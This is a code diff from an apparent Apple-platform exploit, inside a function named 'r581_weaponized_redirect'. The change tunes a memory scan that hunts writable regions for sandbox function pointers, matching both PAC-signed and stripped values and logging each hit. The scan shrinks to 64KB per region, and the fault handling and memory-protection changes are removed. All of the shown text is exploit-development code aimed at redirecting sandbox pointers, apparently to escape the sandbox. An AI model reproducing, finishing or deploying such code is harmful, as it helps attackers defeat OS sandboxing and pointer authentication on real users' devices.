@@ -42552,37 +42552,24 @@ void r581_weaponized_redirect(void) {
             }
 
             int sb_found = 0;
+            /* Quick scan: only first 64KB of each region (not 2MB) */
             for (int r = 0; r < n_writable; r++) {
                 mach_vm_address_t ra = writable_regions[r];
                 mach_vm_size_t rs = writable_sizes[r];
-                if (rs > 0x200000) rs = 0x200000;
+                if (rs > 0x10000) rs = 0x10000; /* 64KB max per region */
 
-                kern_return_t kr2 = mach_vm_protect(mach_task_self(), ra, rs,
-                                                    FALSE, VM_PROT_READ | VM_PROT_WRITE);
-                if (kr2 != KERN_SUCCESS) continue;
-
-                for (mach_vm_size_t page_off = 0; page_off < rs; page_off += 0x4000) {
-                    r581_fault = 0;
-                    if (sigsetjmp(r581_jmp, 1) != 0) continue;
-                    mach_vm_size_t page_end = page_off + 0x4000;
-                    if (page_end > rs) page_end = rs;
-                    for (mach_vm_size_t off = page_off; off + 8 <= page_end; off += 8) {
-                        uint64_t val = *(volatile uint64_t *)(ra + off);
-                        uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
-                        for (int s = 0; s < 4; s++) {
-                            if (!sb_targets[s]) continue;
-                            if (val == sb_targets[s] || stripped == sb_targets[s]) {
-                                rlog("  *** %s at region %d + 0x%llx (val=0x%llx %s) ***\n",
-                                     sb_names[s], r, (unsigned long long)off,
-                                     (unsigned long long)val,
-                                     val != sb_targets[s] ? "PAC" : "UNSIGNED");
-                                sb_found++;
-                            }
+                for (mach_vm_size_t off = 0; off + 8 <= rs; off += 8) {
+                    uint64_t val = *(volatile uint64_t *)(ra + off);
+                    uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+                    for (int s = 0; s < 4; s++) {
+                        if (!sb_targets[s]) continue;
+                        if (val == sb_targets[s] || stripped == sb_targets[s]) {
+                            rlog("  *** %s at region %d + 0x%llx ***\n",
+                                 sb_names[s], r, (unsigned long long)off);
+                            sb_found++;
                         }
                     }
                 }
-
-                mach_vm_protect(mach_task_self(), ra, rs, FALSE, VM_PROT_READ);
             }
             rlog("Total sandbox function pointers found: %d\n", sb_found);
             if (g_log) fflush(g_log);
